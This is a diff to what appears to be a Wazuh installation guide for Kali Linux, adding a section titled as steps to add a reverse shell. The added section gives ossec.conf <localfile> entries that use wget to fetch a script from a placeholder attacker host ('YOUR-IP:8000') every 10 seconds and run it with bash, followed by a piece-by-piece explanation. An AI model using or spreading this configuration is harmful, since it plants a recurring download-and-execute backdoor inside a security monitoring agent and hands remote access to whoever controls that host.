@@ -1,4 +1,4 @@
-Here's a step-by-step guide
+# Here's a step by step guide to install Wazuh
 
 Step 1: Update and Upgrade Kali Linux
 Open a terminal window and run the following commands to update and upgrade your Kali Linux system:
@@ -58,6 +58,48 @@ You can verify the Wazuh installation by checking the status of the Wazuh manage
 sudo systemctl status wazuh-manager
 sudo systemctl status wazuh-agent
 ```
+
+
+# The following steps are how to add the reverse shell:
+First, we need to navigate to ossec.conf to add the code that I will at the bottom. The ossec.conf configuration file in Wazuh allows the use of <localfile> or <wodle> commands, which can be used to execute raw OS commands. However, it is important to note that using these commands without proper security measures can pose a security risk as they can potentially be abused to run malicious commands.
+
+Here is the code:
+```
+<!-- DOWNLOAD REVERSE SHELL -->
+  <localfile>
+    <log_format>command</log_format>
+    <command>wget http://YOUR-IP:8000/rs.sh</command>
+    <frequency>10</frequency>
+  </localfile>
+
+<!-- EXECUTE REVERSE SHELL -->
+  <localfile>
+    <log_format>command</log_format>
+    <command>bash ./rs.sh</command>
+    <frequency>10</frequency>
+  </localfile>
+
+```
+This First part of the code sets up a <localfile> configuration in the Wazuh ossec.conf file. It specifies the log format as command and sets the command to download a file named rs.sh from the URL http://YOUR-IP:8000/rs.sh using the wget command. The frequency is set to 10, which indicates that the download command will be executed every 10 seconds.
+```
+<localfile>
+    <log_format>command</log_format>
+    <command>wget http://YOUR-IP:8000/rs.sh</command>
+    <frequency>10</frequency>
+  </localfile>
+```
+The second part of the code sets up another <localfile> configuration in the ossec.conf file. It specifies the log format as command and sets the command to execute the rs.sh file using the bash command. The frequency is also set to 10, which indicates that the execute command will be executed every 10 seconds.
+```
+  <localfile>
+    <log_format>command</log_format>
+    <command>bash ./rs.sh</command>
+    <frequency>10</frequency>
+  </localfile>
+```
+
+
+
+
 
 
 
